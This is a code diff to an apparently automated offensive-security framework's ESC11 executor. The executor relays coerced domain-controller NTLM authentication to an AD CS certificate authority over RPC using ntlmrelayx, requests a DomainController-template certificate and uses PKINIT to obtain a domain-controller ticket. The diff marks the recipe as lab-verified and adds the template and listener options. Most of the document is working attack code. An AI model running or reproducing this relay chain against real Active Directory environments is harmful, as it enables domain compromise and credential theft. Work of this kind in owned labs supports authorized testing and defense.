@@ -15,9 +15,9 @@ the mutating VERIFIED rollback (destroy the issued .pfx/.ccache), the
 ``pre={S0_USER_CREDS}`` / ``eff={DC_TGT}`` capability-state metadata, and the H3
 composed-rollback deferral -- is inherited unchanged from ESC8's base.
 
-``verified_recipe=False`` (recipe-known, not lab-proven). ESC11 adds one param,
-``ca`` (the issuing CA name, required by ``-icpr-ca-name``). UNVERIFIED: the
-``-rpc-mode ICPR -icpr-ca-name`` invocation and the ESC11 markers (pin in-lab).
+The RPC relay, certificate issuance, PKINIT, and key-material rollback were
+proved in the owned GOAD ESSOS lab on 29 Nov 2026. ESC11 adds one param,
+``ca`` (the issuing CA name, required by ``-icpr-ca-name``).
 """
 from __future__ import annotations
 
@@ -25,15 +25,15 @@ from typing import Any
 
 from ..recommend import ParamSpec
 from .base import ExecutorContext
-from .esc8 import _ADCSRelayFrontExecutor
+from .esc8 import _ADCSRelayFrontExecutor, _SMB_ONLY_LISTENER, _relay_binary
 
 
 class ESC11Executor(_ADCSRelayFrontExecutor):
     technique = "ESC11"
-    recipe_ref = ("N1 ESC11 = ntlmrelayx -t rpc://<ca_host> -rpc-mode ICPR "
-                  "-icpr-ca-name <ca> --adcs ; coerce <victim_dc> ; PKINIT with the "
-                  "issued pfx ; ROLLBACK destroy key material "
-                  "(recipe-known, NOT lab-proven)")
+    recipe_ref = ("GOAD-verified ESC11: ntlmrelayx -t rpc://<ca_host> "
+                  "-rpc-mode ICPR -icpr-ca-name <ca> --adcs "
+                  "--template DomainController; coerce <victim_dc> to local SMB "
+                  "listener; PKINIT with issued pfx; destroy key material")
 
     def _extra_param_specs(self, ctx: ExecutorContext, finding) -> list[ParamSpec]:
         entity = finding.entity or {}
@@ -51,5 +51,8 @@ class ESC11Executor(_ADCSRelayFrontExecutor):
     def _listener_argv(self, cfg, v: dict[str, Any]) -> list[str]:
         ca_host = v["ca_host"]
         ca = v.get("ca") or ""
-        return ["impacket-ntlmrelayx", "-t", f"rpc://{ca_host}",
-                "-rpc-mode", "ICPR", "-icpr-ca-name", ca, "--adcs", "-smb2support"]
+        template = v.get("template") or "DomainController"
+        return [_relay_binary(), "-t", f"rpc://{ca_host}",
+                "-rpc-mode", "ICPR", "-icpr-ca-name", ca, "--adcs",
+                "--template", template, "-smb2support",
+                *_SMB_ONLY_LISTENER]
